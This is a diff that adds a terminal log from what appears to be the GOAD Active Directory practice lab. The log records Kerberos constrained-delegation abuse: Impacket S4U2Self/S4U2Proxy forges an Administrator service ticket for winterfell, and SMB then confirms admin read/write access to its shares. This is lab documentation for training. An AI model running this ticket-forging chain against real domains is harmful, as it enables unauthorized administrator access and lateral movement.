@@ -1,0 +1,29 @@
+# 2026-06-27T10:09:18-10:00
+# phase: 4.4_lateral-movement
+# tag:   02_constrained-deleg-abuse
+# command: bash /home/kali/Desktop/GOAD-DOC/4.4_lateral-movement/_helpers/delegation_abuse.sh
+---
+[*] Step 1: S4U2Self + S4U2Proxy -- forge TGS as Administrator for CIFS/winterfell.north.sevenkingdoms.local
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[-] CCache file is not found. Skipping...
+[*] Getting TGT for user
+[*] Impersonating Administrator
+[*] Requesting S4U2self
+[*] Requesting S4U2Proxy
+[*] Saving ticket in Administrator@CIFS_winterfell.north.sevenkingdoms.local@NORTH.SEVENKINGDOMS.LOCAL.ccache
+
+[*] Step 2: Forged TGS saved to:
+-rw-rw-r-- 1 kali kali 1868 Jun 27 10:09 /tmp/Administrator@CIFS_winterfell.north.sevenkingdoms.local@NORTH.SEVENKINGDOMS.LOCAL.ccache
+
+[*] Step 3: Use the ticket to access winterfell.north.sevenkingdoms.local as Administrator
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       [*] Windows 10 / Server 2019 Build 17763 x64 (name:WINTERFELL) (domain:north.sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       [+] north.sevenkingdoms.local\Administrator from ccache (Pwn3d!)
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       [*] Enumerated shares
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       Share           Permissions     Remark
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       -----           -----------     ------
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       ADMIN$          READ,WRITE      Remote Admin
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       C$              READ,WRITE      Default share
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       IPC$            READ            Remote IPC
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       NETLOGON        READ,WRITE      Logon server share
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       SYSVOL          READ,WRITE      Logon server share
